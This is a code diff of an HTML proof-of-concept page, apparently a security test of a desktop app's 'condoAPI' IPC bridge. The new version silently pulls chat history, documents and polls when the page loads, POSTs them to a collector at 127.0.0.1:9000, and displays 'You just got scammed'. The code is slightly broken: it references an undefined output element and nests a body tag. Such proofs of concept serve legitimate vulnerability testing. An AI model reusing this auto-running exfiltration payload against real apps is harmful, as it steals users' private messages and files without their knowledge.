@@ -1,46 +1,45 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>V1 IPC Test</title>
+    <title>V1 - IPC Security Test</title>
 </head>
 <body>
     <h1>V1 - Remote IPC Test</h1>
-    <button onclick="testIPC()">Test IPC access</button>
-    <pre id="result">Waiting for test...</pre>
 
     <script>
-        async function testIPC() {
-            const output = document.getElementById("result");
+        window.addEventListener("DOMContentLoaded", async () => {
 
             try {
-                if (!window.condoAPI) {
-                    output.textContent = "No condoAPI bridge available.";
-                    return;
-                }
+                const history = await window.condoAPI.invoke("chat:history");
+                const documents = await window.condoAPI.invoke("docs:list");
+                const polls = await window.condoAPI.invoke("poll:list");
 
-                const result = await window.condoAPI.invoke(
-                    "poll:create",
-                    {
-                        question: "V1 Security Test",
-                        options: ["Option A", "Option B"]
-                    }
-                );
+                const data = JSON.stringify({
+                    history,
+                    documents,
+                    polls
+                });
 
-                output.textContent = JSON.stringify(result, null, 2);
+                output.textContent = data;
+
+                const response = await fetch("http://127.0.0.1:9000", {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "text/plain"
+                    },
+                    body: data
+                });
+
+                console.log("Response:", response.status);
+
             } catch (error) {
-                output.textContent = String(error);
+                output.textContent = "Error: " + error.message;
+                console.error(error);
             }
-        }
+        });
     </script>
-    <button onclick="leak()">Leak chat history and docs</button>
-        <pre id="result">Waiting for leak...</pre>
-    <script>
-        async function leak() {
-        const history = await window.condoAPI.invoke("chat:history");
-        const docs = await window.condoAPI.invoke("docs:list");
-        document.getElementById("result").textContent =
-            JSON.stringify({ history, docs }, null, 2);
-        }
-    </script>
+    <body>
+        You just got scammed
+    </body>
 </body>
 </html>
